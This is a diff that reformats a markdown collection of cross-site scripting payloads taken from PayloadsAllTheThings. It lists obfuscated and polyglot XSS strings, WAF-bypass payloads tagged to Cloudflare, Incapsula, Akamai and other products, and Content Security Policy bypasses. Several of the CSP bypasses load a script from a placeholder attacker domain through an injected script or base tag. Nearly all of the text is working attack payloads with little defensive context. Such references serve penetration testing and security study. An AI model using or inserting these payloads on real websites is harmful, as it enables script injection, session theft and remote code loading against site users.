 [][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]][([][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]]+[])[!+[]+!+[]+!+[]]+(!![]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]])[+!+[]+[+[]]]+([][[]]+[])[+!+[]]+(![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[+!+[]]+([][[]]+[])[+[]]+([][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]])[+!+[]+[+[]]]+(!![]+[])[+!+[]]]((![]+[])[+!+[]]+(![]+[])[!+[]+!+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]+(!![]+[])[+[]]+(![]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]])[!+[]+!+[]+[+[]]]+[+!+[]]+(!![]+[][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]+[])[+[]]+(!![]+[])[!+[]+!+[]+!+[]]+(!![]+[])[+!+[]]])[!+[]+!+[]+[+[]]])()
 ```
 
-Sources:
+**Referensi:**
 - http://www.jsfuck.com/
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/1%20-%20XSS%20Filter%20Bypass.md#bypass-using-jsfuck
 
-## 2 - XSS Polyglot
+---
+
+## 38. 2 - XSS Polyglot
 
 A polyglot XSS is a type of cross-site scripting (XSS) payload designed to work across multiple contexts within a web application, such as HTML, JavaScript, and attributes. It exploits the application’s inability to properly sanitize input in different parsing scenarios.
 
-- Polyglot XSS - 0xsobky javascript Copy jaVasCript : /*-/*`/*\`/*'/*"/**/ ( /* */ oNcliCk= alert () ) //%0D%0A%0D%0A//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
-- Polyglot XSS - Ashar Javed javascript Copy ">><marquee><img src=x onerror=confirm(1)></marquee>" >< /plaintext\></ |\><plaintext/onmouseover=prompt(1) ><script>prompt(1)</script>@gmail.com<isindex formaction=javascript:alert(/XSS/) type=submit>'-->" ></script><script>alert(1)</script>"><img/id="confirm&lpar; 1)"/alt="/"src="/"onerror=eval(id&%23x29;>'"><img src="http: //i.imgur.com/P8mL8.jpg">
-- Polyglot XSS - Mathias Karlsson javascript Copy " onclick=alert(1)//<button ‘ onclick=alert(1)//> */ alert(1)//
-- Polyglot XSS - Rsnake javascript Copy ';alert(String.fromCharCode(88,83,83))//' ; alert ( String . fromCharCode ( 88 , 83 , 83 )) //";alert(String.fromCharCode (88,83,83))//";alert(String.fromCharCode(88,83,83))//-- ></SCRIPT>">'><SCRIPT>alert(String.fromCharCode(88,83,83)) </SCRIPT>
-- Polyglot XSS - Daniel Miessler javascript 14 lines Copy 1 2 3 4 5 6 7 8 9 10 11 12 13 14 ';alert(String.fromCharCode(88,83,83))//' ; alert ( String . fromCharCode ( 88 , 83 , 83 )) //";alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//--></SCRIPT>">'><SCRIPT>alert(String.fromCharCode(88,83,83))</SCRIPT> “ onclick= alert ( 1 ) //<button ‘ onclick=alert(1)//> */ alert(1)// '">><marquee><img src=x onerror=confirm(1)></marquee>"></plaintext\></|\><plaintext/onmouseover=prompt(1)><script>prompt(1)</script>@gmail.com<isindex formaction=javascript:alert(/XSS/) type=submit>' --> "></script><script>alert(1)</script>" > <img/id="confirm &lpar; 1)"/alt="/"src="/"onerror=eval(id&%23x29;>'"> < img src = "http://i.imgur.com/P8mL8.jpg" > javascript://'/ </ title > </ style > < /textarea></ script>--> <p" onclick=alert()//> * /alert()/ * javascript : //--></script></title></style>"/</textarea>*/<alert()/*' onclick=alert()//>a javascript : //</title>"/</script></style></textarea/-->*/<alert()/*' onclick=alert()//>/ javascript : //</title></style></textarea>--></script><a"//' onclick=alert()//>*/alert()/* javascript : //'//" --></textarea></style></script></title><b onclick= alert()//>*/alert()/* javascript : //</title></textarea></style></script --><li '//" '*/alert()/*', onclick=alert()// javascript : alert () //--></script></textarea></style></title><a"//' onclick=alert()//>*/alert()/* -->< /script></ title>< /style>"/ < /textarea><a' onclick=alert()/ />*/ alert () /* /</title/'/</style/</script/</textarea/--><p" onclick=alert()//>*/ alert () /* javascript://--></title></style></textarea></script><svg "//' onclick=alert()// /</title/'/</style/</script/--><p" onclick=alert()//>*/ alert () /*
-- Polyglot XSS - @s0md3v [image : https://pbs.twimg.com/media/DWiLk3UX4AE0jJs.jpg ] javascript Copy --> '"/></sCript><svG x=">" onload=(co\u006efirm)``> [image : https://pbs.twimg.com/media/DWfIizMVwAE2b0g.jpg:large ] javascript Copy <svg%0Ao%00nload=% 09 ((pro\u006dpt))() //
-- Polyglot XSS - from @filedescriptor's Polyglot Challenge javascript 11 lines Copy 1 2 3 4 5 6 7 8 9 10 11 // Author: crlf javascript : "/*'/*`/*--></noscript></title></textarea></style></template></noembed></script><html \" onmouseover=/*&lt;svg/*/onload=alert()//> // Author: europa javascript:" /*'/*`/*\" /*</title></style></textarea></noscript></noembed></template></script/-->&lt;svg/onload=/*<html/*/ onmouseover= alert () //> // Author: EdOverflow javascript : "/*\"/*`/*' /*</template></textarea></noembed></noscript></title></style></script>-->&lt;svg onload=/*<html/*/onmouseover=alert()//> // Author: h1/ragnar javascript:`//" //\"//</title></textarea></style></noscript></noembed></script></template>&lt;svg/onload='/*--><html */ onmouseover=alert()//'>`
-- Polyglot XSS - from brutelogic javascript Copy JavaScript : //%250Aalert?.(1)//'/*\'/*"/*\"/*`/*\`/*%26apos;)/*<!--></Title/</Style/</Script/</textArea/</iFrame/</noScript>\74k<K/contentEditable/autoFocus/OnFocus=/*${/*/;{/**/(alert)(1)}//><Base/Href=//X55.is\76-->
+- Polyglot XSS - 0xsobky
+  ```javascript
+  jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0D%0A//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
+  ```
+- Polyglot XSS - Ashar Javed
+  ```javascript
+  ">><marquee><img src=x onerror=confirm(1)></marquee>" ></plaintext\></|\><plaintext/onmouseover=prompt(1) ><script>prompt(1)</script>@gmail.com<isindex formaction=javascript:alert(/XSS/) type=submit>'-->" ></script><script>alert(1)</script>"><img/id="confirm&lpar; 1)"/alt="/"src="/"onerror=eval(id&%23x29;>'"><img src="http: //i.imgur.com/P8mL8.jpg">
+  ```
+- Polyglot XSS - Mathias Karlsson
+  ```javascript
+  " onclick=alert(1)//<button ‘ onclick=alert(1)//> */ alert(1)//
+  ```
+- Polyglot XSS - Rsnake
+  ```javascript
+  ';alert(String.fromCharCode(88,83,83))//';alert(String. fromCharCode(88,83,83))//";alert(String.fromCharCode (88,83,83))//";alert(String.fromCharCode(88,83,83))//-- ></SCRIPT>">'><SCRIPT>alert(String.fromCharCode(88,83,83)) </SCRIPT>
+  ```
+- Polyglot XSS - Daniel Miessler
+  ```javascript
+  ';alert(String.fromCharCode(88,83,83))//';alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//--></SCRIPT>">'><SCRIPT>alert(String.fromCharCode(88,83,83))</SCRIPT>
+  “ onclick=alert(1)//<button ‘ onclick=alert(1)//> */ alert(1)//
+  '">><marquee><img src=x onerror=confirm(1)></marquee>"></plaintext\></|\><plaintext/onmouseover=prompt(1)><script>prompt(1)</script>@gmail.com<isindex formaction=javascript:alert(/XSS/) type=submit>'-->"></script><script>alert(1)</script>"><img/id="confirm&lpar;1)"/alt="/"src="/"onerror=eval(id&%23x29;>'"><img src="http://i.imgur.com/P8mL8.jpg">
+  javascript://'/</title></style></textarea></script>--><p" onclick=alert()//>*/alert()/*
+  javascript://--></script></title></style>"/</textarea>*/<alert()/*' onclick=alert()//>a
+  javascript://</title>"/</script></style></textarea/-->*/<alert()/*' onclick=alert()//>/
+  javascript://</title></style></textarea>--></script><a"//' onclick=alert()//>*/alert()/*
+  javascript://'//" --></textarea></style></script></title><b onclick= alert()//>*/alert()/*
+  javascript://</title></textarea></style></script --><li '//" '*/alert()/*', onclick=alert()//
+  javascript:alert()//--></script></textarea></style></title><a"//' onclick=alert()//>*/alert()/*
+  --></script></title></style>"/</textarea><a' onclick=alert()//>*/alert()/*
+  /</title/'/</style/</script/</textarea/--><p" onclick=alert()//>*/alert()/*
+  javascript://--></title></style></textarea></script><svg "//' onclick=alert()//
+  /</title/'/</style/</script/--><p" onclick=alert()//>*/alert()/*
+  ```
+- Polyglot XSS - [@s0md3v](https://twitter.com/s0md3v/status/966175714302144514) [[image : https://pbs.twimg.com/media/DWiLk3UX4AE0jJs.jpg ]](https://pbs.twimg.com/media/DWiLk3UX4AE0jJs.jpg)
+  ```javascript
+  -->'"/></sCript><svG x=">" onload=(co\u006efirm)``>
+  ```
 
-Sources:
+  [[image : https://pbs.twimg.com/media/DWfIizMVwAE2b0g.jpg:large ]](https://pbs.twimg.com/media/DWfIizMVwAE2b0g.jpg:large)
+
+  ```javascript
+  <svg%0Ao%00nload=%09((pro\u006dpt))()//
+  ```
+- Polyglot XSS - from [@filedescriptor's Polyglot Challenge](https://web.archive.org/web/20190617111911/https://polyglot.innerht.ml/)
+  ```javascript
+  // Author: crlf
+  javascript:"/*'/*`/*--></noscript></title></textarea></style></template></noembed></script><html \" onmouseover=/*&lt;svg/*/onload=alert()//>
+  
+  // Author: europa
+  javascript:"/*'/*`/*\" /*</title></style></textarea></noscript></noembed></template></script/-->&lt;svg/onload=/*<html/*/onmouseover=alert()//>
+  
+  // Author: EdOverflow
+  javascript:"/*\"/*`/*' /*</template></textarea></noembed></noscript></title></style></script>-->&lt;svg onload=/*<html/*/onmouseover=alert()//>
+  
+  // Author: h1/ragnar
+  javascript:`//"//\"//</title></textarea></style></noscript></noembed></script></template>&lt;svg/onload='/*--><html */ onmouseover=alert()//'>`
+  ```
+- Polyglot XSS - from [brutelogic](https://web.archive.org/web/20210623151016/https://brutelogic.com.br/blog/building-xss-polyglots/)
+  ```javascript
+  JavaScript://%250Aalert?.(1)//'/*\'/*"/*\"/*`/*\`/*%26apos;)/*<!--></Title/</Style/</Script/</textArea/</iFrame/</noScript>\74k<K/contentEditable/autoFocus/OnFocus=/*${/*/;{/**/(alert)(1)}//><Base/Href=//X55.is\76-->
+  ```
+
+**Referensi:**
 - https://twitter.com/s0md3v/status/966175714302144514
 - https://pbs.twimg.com/media/DWiLk3UX4AE0jJs.jpg
 - https://pbs.twimg.com/media/DWfIizMVwAE2b0g.jpg:large
@@ -821,273 +793,321 @@ Sources:
 - https://web.archive.org/web/20210623151016/https://brutelogic.com.br/blog/building-xss-polyglots/
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/2%20-%20XSS%20Polyglot.md#polyglot-xss
 
-## 3 - XSS Common WAF Bypass
+---
+
+## 39. 3 - XSS Common WAF Bypass
 
 > WAFs are designed to filter out malicious content by inspecting incoming and outgoing traffic for patterns indicative of attacks. Despite their sophistication, WAFs often struggle to keep up with the diverse methods attackers use to obfuscate and modify their payloads to circumvent detection.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/3%20-%20XSS%20Common%20WAF%20Bypass.md#common-waf-bypass
 
-## Cloudflare
+---
 
-- 25st January 2021 - @Bohdan Korzhynskyi javascript 2 lines Copy 1 2 <svg/onrandom=random onload= confirm ( 1 )> < video onnull = null onmouseover = confirm(1) >
-- 21st April 2020 - @Bohdan Korzhynskyi javascript Copy <svg/ OnLoad = "`${prompt``}`" >
-- 22nd August 2019 - @Bohdan Korzhynskyi javascript Copy <svg/onload=%26nbsp;alert `bohdan` +
-- 5th June 2019 - @Bohdan Korzhynskyi javascript Copy 1 '"><img/src/onerror=.1|alert``>
-- 3rd June 2019 - @Bohdan Korzhynskyi javascript 3 lines Copy 1 2 3 <svg onload=prompt% 26 %230000000040 document . domain )> < svg onload = prompt%26%23x000000028;document.domain) > xss'"> < iframe srcdoc = '%26lt;script>;prompt`${document.domain}`%26lt;/script>' >
-- 22nd March 2019 - @RakeshMane10 javascript Copy <svg/onload=&# 97 &# 108 &# 101 &# 114 &# 00116 &# 40 &# 41 &#x2f&#x2f
-- 27th February 2018 html Copy < a href = "j &Tab; a &Tab; v &Tab; asc &NewLine; ri &Tab; pt &colon; &lpar; a &Tab; l &Tab; e &Tab; r &Tab; t &Tab; (document.domain) &rpar; " > X </ a >
+## 40. Cloudflare
 
-Sources:
+- 25st January 2021 - [@Bohdan Korzhynskyi](https://twitter.com/bohdansec)
+  ```javascript
+  <svg/onrandom=random onload=confirm(1)>
+  <video onnull=null onmouseover=confirm(1)>
+  ```
+- 21st April 2020 - [@Bohdan Korzhynskyi](https://twitter.com/bohdansec)
+  ```javascript
+  <svg/OnLoad="`${prompt``}`">
+  ```
+- 22nd August 2019 - [@Bohdan Korzhynskyi](https://twitter.com/bohdansec)
+  ```javascript
+  <svg/onload=%26nbsp;alert`bohdan`+
+  ```
+- 5th June 2019 - [@Bohdan Korzhynskyi](https://twitter.com/bohdansec)
+  ```javascript
+  1'"><img/src/onerror=.1|alert``>
+  ```
+- 3rd June 2019 - [@Bohdan Korzhynskyi](https://twitter.com/bohdansec)
+  ```javascript
+  <svg onload=prompt%26%230000000040document.domain)>
+  <svg onload=prompt%26%23x000000028;document.domain)>
+  xss'"><iframe srcdoc='%26lt;script>;prompt`${document.domain}`%26lt;/script>'>
+  ```
+- 22nd March 2019 - @RakeshMane10
+  ```javascript
+  <svg/onload=&#97&#108&#101&#114&#00116&#40&#41&#x2f&#x2f
+  ```
+- 27th February 2018
+  ```html
+  <a href="j&Tab;a&Tab;v&Tab;asc&NewLine;ri&Tab;pt&colon;&lpar;a&Tab;l&Tab;e&Tab;r&Tab;t&Tab;(document.domain)&rpar;">X</a>
+  ```
+
+**Referensi:**
 - https://twitter.com/bohdansec
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/3%20-%20XSS%20Common%20WAF%20Bypass.md#cloudflare
 
-## Chrome Auditor
+---
+
+## 41. Chrome Auditor
 
 NOTE: Chrome Auditor is deprecated and removed on latest version of Chrome and Chromium Browser.
 
-- 9th August 2018 javascript Copy </script><svg><script> alert ( 1 )-%26apos%3B
+- 9th August 2018
+  ```javascript
+  </script><svg><script>alert(1)-%26apos%3B
+  ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/3%20-%20XSS%20Common%20WAF%20Bypass.md#chrome-auditor
 
-## Incapsula WAF
+---
 
-- 11th May 2019 - @daveysec javascript Copy <svg onload\r\n=$. globalEval ( "al" + "ert()" );>
-- 8th March 2018 - @Alra3ees javascript 2 lines Copy 1 2 anythinglr00< /script><script>alert(document.domain)</ script>uxldz anythinglr00%3c%2fscript%3e%3cscript%3ealert( document . domain )%3c%2fscript%3euxldz
-- 11th September 2018 - @c0d3G33k javascript Copy <object data= 'data:text/html;;;;;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==' ></object>
+## 42. Incapsula WAF
 
-Sources:
+- 11th May 2019 - [@daveysec](https://twitter.com/daveysec/status/1126999990658670593)
+  ```javascript
+  <svg onload\r\n=$.globalEval("al"+"ert()");>
+  ```
+- 8th March 2018 - [@Alra3ees](https://twitter.com/Alra3ees/status/971847839931338752)
+  ```javascript
+  anythinglr00</script><script>alert(document.domain)</script>uxldz
+  anythinglr00%3c%2fscript%3e%3cscript%3ealert(document.domain)%3c%2fscript%3euxldz
+  ```
+- 11th September 2018 - [@c0d3G33k](https://twitter.com/c0d3G33k)
+  ```javascript
+  <object data='data:text/html;;;;;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=='></object>
+  ```
+
+**Referensi:**
 - https://twitter.com/daveysec/status/1126999990658670593
 - https://twitter.com/Alra3ees/status/971847839931338752
 - https://twitter.com/c0d3G33k
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/3%20-%20XSS%20Common%20WAF%20Bypass.md#incapsula-waf
 
-## Akamai WAF
+---
 
-- 18th June 2018 - @zseano javascript Copy ? "></script><base%20c%3D=href%3Dhttps:\mysite>
-- 28th October 2018 - @s0md3v svg Copy <dETAILS%0aopen%0aonToGgle%0a=%0aa=prompt,a() x>
+## 43. Akamai WAF
 
-Sources:
+- 18th June 2018 - [@zseano](https://twitter.com/zseano)
+  ```javascript
+  ?"></script><base%20c%3D=href%3Dhttps:\mysite>
+  ```
+- 28th October 2018 - [@s0md3v](https://twitter.com/s0md3v/status/1056447131362324480)
+  ```svg
+  <dETAILS%0aopen%0aonToGgle%0a=%0aa=prompt,a() x>
+  ```
+
+**Referensi:**
 - https://twitter.com/zseano
 - https://twitter.com/s0md3v/status/1056447131362324480
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/3%20-%20XSS%20Common%20WAF%20Bypass.md#akamai-waf
 
-## WordFence WAF
+---
 
-- 12th September 2018 - @brutelogic html Copy < a href = javas&#99;ript:alert(1) >
+## 44. WordFence WAF
 
-Sources:
+- 12th September 2018 - [@brutelogic](https://twitter.com/brutelogic)
+  ```html
+  <a href=javas&#99;ript:alert(1)>
+  ```
+
+**Referensi:**
 - https://twitter.com/brutelogic
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/3%20-%20XSS%20Common%20WAF%20Bypass.md#wordfence-waf
 
-## Fortiweb WAF
+---
 
-- 9th July 2019 - @rezaduty javascript Copy \u003e\u003c\u0068\u0031 onclick= alert ( '1' )\u003e
+## 45. Fortiweb WAF
 
-Sources:
+- 9th July 2019 - [@rezaduty](https://twitter.com/rezaduty)
+  ```javascript
+  \u003e\u003c\u0068\u0031 onclick=alert('1')\u003e
+  ```
+
+**Referensi:**
 - https://twitter.com/rezaduty
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/3%20-%20XSS%20Common%20WAF%20Bypass.md#fortiweb-waf
 
-## 4 - CSP Bypass
+---
+
+## 46. 4 - CSP Bypass
 
 > A Content Security Policy (CSP) is a security feature that helps prevent cross-site scripting (XSS), data injection attacks, and other code-injection vulnerabilities in web applications. It works by specifying which sources of content (like scripts, styles, images, etc.) are allowed to load and execute on a webpage.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/4%20-%20CSP%20Bypass.md#csp-bypass
 
-## Tools
+---
 
-- gmsgadget.com - GMSGadget (Give Me a Script Gadget) is a collection of JavaScript gadgets that can be used to bypass XSS mitigations such as Content Security Policy (CSP) and HTML sanitizers like DOMPurify.
-- csp-evaluator.withgoogle.com - CSP Evaluator allows developers and security experts to check if a Content Security Policy (CSP) serves as a strong mitigation against cross-site scripting attacks.
+## 47. Tools
 
-Sources:
+- [gmsgadget.com](https://gmsgadget.com/) - GMSGadget (Give Me a Script Gadget) is a collection of JavaScript gadgets that can be used to bypass XSS mitigations such as Content Security Policy (CSP) and HTML sanitizers like DOMPurify.
+- [csp-evaluator.withgoogle.com](https://csp-evaluator.withgoogle.com) - CSP Evaluator allows developers and security experts to check if a Content Security Policy (CSP) serves as a strong mitigation against cross-site scripting attacks.
+
+**Referensi:**
 - https://gmsgadget.com/
 - https://csp-evaluator.withgoogle.com
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/4%20-%20CSP%20Bypass.md#tools
 
-## Bypass CSP using JSONP
+---
 
-Requirements
-:
+## 48. Bypass CSP using JSONP
 
-- CSP: script-src 'self' https://www.google.com https://www.youtube.com; object-src 'none';
+**Requirements**:
 
-Payload
-:
+- CSP: `script-src 'self' https://www.google.com https://www.youtube.com; object-src 'none';`
+
+**Payload**:
 
 Use a callback function from a whitelisted source listed in the CSP.
 
-- Google Search: //google.com/complete/search?client=chrome&jsonp=alert(1);
-- Google Account: https://accounts.google.com/o/oauth2/revoke?callback=alert(1337)
-- Google Translate: https://translate.googleapis.com/$discovery/rest?version=v3&callback=alert();
-- Youtube: https://www.youtube.com/oembed?callback=alert;
+- Google Search: `//google.com/complete/search?client=chrome&jsonp=alert(1);`
+- Google Account: `https://accounts.google.com/o/oauth2/revoke?callback=alert(1337)`
+- Google Translate: `https://translate.googleapis.com/$discovery/rest?version=v3&callback=alert();`
+- Youtube: `https://www.youtube.com/oembed?callback=alert;`
 - Intruders/jsonp_endpoint.txt
-- JSONBee/jsonp.txt
+- [JSONBee/jsonp.txt](https://github.com/zigoo0/JSONBee/blob/master/jsonp.txt)
 
-javascript
-Copy
-
-```
+```javascript
 <script/src=//google.com/complete/search?client=chrome%26jsonp=alert(1);>"
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/zigoo0/JSONBee/blob/master/jsonp.txt
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/4%20-%20CSP%20Bypass.md#bypass-csp-using-jsonp
 
-## Bypass CSP default-src
+---
 
-Requirements
-:
+## 49. Bypass CSP default-src
 
-- CSP like Content-Security-Policy: default-src 'self' 'unsafe-inline'; ,
+**Requirements**:
 
-Payload
-:
+- CSP like `Content-Security-Policy: default-src 'self' 'unsafe-inline';`,
 
-http://example.lab/csp.php?xss=f=document.createElement%28"iframe"%29;f.id="pwn";f.src="/robots.txt";f.onload=%28%29=>%7Bx=document.createElement%28%27script%27%29;x.src=%27//[ATTACKER.DOMAIN.TLD]/csp.js%27;pwn.contentWindow.document.body.appendChild%28x%29%7D;document.body.appendChild%28f%29;
+**Payload**:
 
-javascript
-3 lines
-Copy
+`http://example.lab/csp.php?xss=f=document.createElement%28"iframe"%29;f.id="pwn";f.src="/robots.txt";f.onload=%28%29=>%7Bx=document.createElement%28%27script%27%29;x.src=%27//[ATTACKER.DOMAIN.TLD]/csp.js%27;pwn.contentWindow.document.body.appendChild%28x%29%7D;document.body.appendChild%28f%29;`
 
-```
+```javascript
 script=document.createElement('script');
 script.src='//[ATTACKER.DOMAIN.TLD]/csp.js';
 window.frames[0].document.head.appendChild(script);
 ```
 
-Source:
-lab.wallarm.com
+Source: [lab.wallarm.com](https://lab.wallarm.com/how-to-trick-csp-in-letting-you-run-whatever-you-want-73cb5ff428aa)
 
-Sources:
+**Referensi:**
 - https://lab.wallarm.com/how-to-trick-csp-in-letting-you-run-whatever-you-want-73cb5ff428aa
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/4%20-%20CSP%20Bypass.md#bypass-csp-default-src
 
-## Bypass CSP inline eval
+---
 
-Requirements
-:
+## 50. Bypass CSP inline eval
 
-- CSP inline or eval
+**Requirements**:
 
-Payload
-:
+- CSP `inline` or `eval`
 
-javascript
-Copy
+**Payload**:
 
-```
+```javascript
 d=document;f=d.createElement("iframe");f.src=d.querySelector('link[href*=".css"]').href;d.body.append(f);s=d.createElement("script");s.src="https://[ATTACKER.DOMAIN.TLD]";setTimeout(function(){f.contentWindow.document.head.append(s);},1000)
 ```
 
-Source:
-Rhynorater
+Source: [Rhynorater](https://gist.github.com/Rhynorater/311cf3981fda8303d65c27316e69209f)
 
-Sources:
+**Referensi:**
 - https://gist.github.com/Rhynorater/311cf3981fda8303d65c27316e69209f
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/4%20-%20CSP%20Bypass.md#bypass-csp-inline-eval
 
-## Bypass CSP script-src self
+---
 
-Requirements
-:
+## 51. Bypass CSP script-src self
 
-- CSP like script-src self
+**Requirements**:
 
-Payload
-:
+- CSP like `script-src self`
 
-javascript
-Copy
+**Payload**:
 
-```
+```javascript
 <object data="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="></object>
 ```
 
-Source:
-@akita_zen
+Source: [@akita_zen](https://twitter.com/akita_zen)
 
-Sources:
+**Referensi:**
 - https://twitter.com/akita_zen
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/4%20-%20CSP%20Bypass.md#bypass-csp-script-src-self
 
-## Bypass CSP script-src data
+---
 
-Requirements
-:
+## 52. Bypass CSP script-src data
 
-- CSP like script-src 'self' data: as warned about in the official mozilla documentation .
+**Requirements**:
 
-Payload
-:
+- CSP like `script-src 'self' data:` as warned about in the official [mozilla documentation](https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Content-Security-Policy/script-src).
 
-javascript
-Copy
+**Payload**:
 
-```
+```javascript
 <script src="data:,alert(1)">/</script>
 ```
 
-Source:
-@404death
+Source: [@404death](https://twitter.com/404death/status/1191222237782659072)
 
-Sources:
+**Referensi:**
 - https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Content-Security-Policy/script-src
 - https://twitter.com/404death/status/1191222237782659072
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/4%20-%20CSP%20Bypass.md#bypass-csp-script-src-data
 
-## Bypass CSP unsafe-inline
+---
 
-Requirements
-:
+## 53. Bypass CSP unsafe-inline
 
-- CSP: script-src https://google.com 'unsafe-inline';
+**Requirements**:
 
-Payload
-:
+- CSP: `script-src https://google.com 'unsafe-inline';`
 
-javascript
-Copy
+**Payload**:
 
-```
+```javascript
 "/><script>alert(1);</script>
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/4%20-%20CSP%20Bypass.md#bypass-csp-unsafe-inline
 
-## Bypass CSP nonce
+---
 
-Requirements
-:
+## 54. Bypass CSP nonce
 
-- CSP like script-src 'nonce-RANDOM_NONCE'
-- Imported JS file with a relative link: <script src='/PATH.js'></script>
+**Requirements**:
 
-Payload
-:
+- CSP like `script-src 'nonce-RANDOM_NONCE'`
+- Imported JS file with a relative link: `<script src='/PATH.js'></script>`
 
-- Inject a base tag. html Copy < base href = http://[ATTACKER.DOMAIN.TLD] >
-- Host your custom js file at the same path that one of the website's script. ps1 Copy http://[ATTACKER.DOMAIN.TLD]/PATH.js
+**Payload**:
 
-Sources:
+- Inject a base tag.
+  ```html
+  <base href=http://[ATTACKER.DOMAIN.TLD]>
+  ```
+- Host your custom js file at the same path that one of the website's script.
+  ```shell
+  http://[ATTACKER.DOMAIN.TLD]/PATH.js
+  ```
+
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/4%20-%20CSP%20Bypass.md#bypass-csp-nonce
 
-## Bypass CSP header sent by PHP
+---
 
-Requirements
-:
+## 55. Bypass CSP header sent by PHP
 
-- CSP sent by PHP header() function
+**Requirements**:
 
-Payload
-:
+- CSP sent by PHP `header()` function
 
-In default
-php:apache
-image configuration, PHP cannot modify headers when the response's data has already been written. This event occurs when a warning is raised by PHP engine.
+**Payload**:
+
+In default `php:apache` image configuration, PHP cannot modify headers when the response's data has already been written. This event occurs when a warning is raised by PHP engine.
 
 Here are several ways to generate a warning:
 
@@ -1095,86 +1115,61 @@ Here are several ways to generate a warning:
 - 1000 $_POST parameters
 - 20 $_FILES
 
-If the
-Warning
-are configured to be displayed you should get these:
+If the **Warning** are configured to be displayed you should get these:
 
-- Warning : PHP Request Startup: Input variables exceeded 1000. To increase the limit change max_input_vars in php.ini. in Unknown on line 0
-- Warning : Cannot modify header information - headers already sent in /var/www/html/index.php on line 2
+- **Warning**: `PHP Request Startup: Input variables exceeded 1000. To increase the limit change max_input_vars in php.ini. in Unknown on line 0`
+- **Warning**: `Cannot modify header information - headers already sent in /var/www/html/index.php on line 2`
 
-ps1
-Copy
-
-```
+```http
 GET /?xss=<script>alert(1)</script>&a&a&a&a&a&a&a&a...[REPEATED &a 1000 times]&a&a&a&a
 ```
 
-Source:
-@pilvar222
+Source: [@pilvar222](https://twitter.com/pilvar222/status/1784618120902005070)
 
-Sources:
+**Referensi:**
 - https://twitter.com/pilvar222/status/1784618120902005070
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/4%20-%20CSP%20Bypass.md#bypass-csp-header-sent-by-php
 
-## Client Side Template Injection
+---
+
+## 56. Client Side Template Injection
 
 The following payloads are based on Client Side Template Injection.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/5%20-%20XSS%20in%20Angular.md#client-side-template-injection
 
-## Client Side Template Injection > Stored/Reflected XSS
+---
 
-ng-app
-directive must be present in a root element to allow the client-side injection (cf.
-AngularJS: API: ngApp
-).
+## 57. Client Side Template Injection > Stored/Reflected XSS
+
